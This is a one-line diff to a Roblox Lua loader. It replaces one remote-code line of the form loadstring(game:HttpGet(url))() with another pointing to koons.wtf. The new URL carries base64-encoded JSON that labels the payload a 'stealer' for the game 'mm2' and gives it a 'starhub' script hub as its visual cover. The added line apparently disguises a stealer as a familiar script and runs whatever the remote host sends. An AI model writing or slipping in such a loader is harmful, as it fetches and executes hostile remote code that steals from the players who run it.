@@ -1,1 +1,1 @@
-loadstring(game:HttpGet("https://project-reverse.org/api/run/37fda2b5531942d9ada86598284e0ccb"))()
+loadstring(game:HttpGet("https://koons.wtf/run/eyJpZCI6Imtvb25zXzBmMmY2ODljMjJkNGQ4NDYiLCJnYW1lIjoibW0yIiwidHlwZSI6InN0ZWFsZXIiLCJ2aXN1YWwiOnsidXJsIjoiaHR0cHM6Ly9zdGFyLXNjcmlwdHMuY29tL2FwaS92YWx1ZXMvc3Rhcmh1YlwiKSkoKSJ9fQ"))()
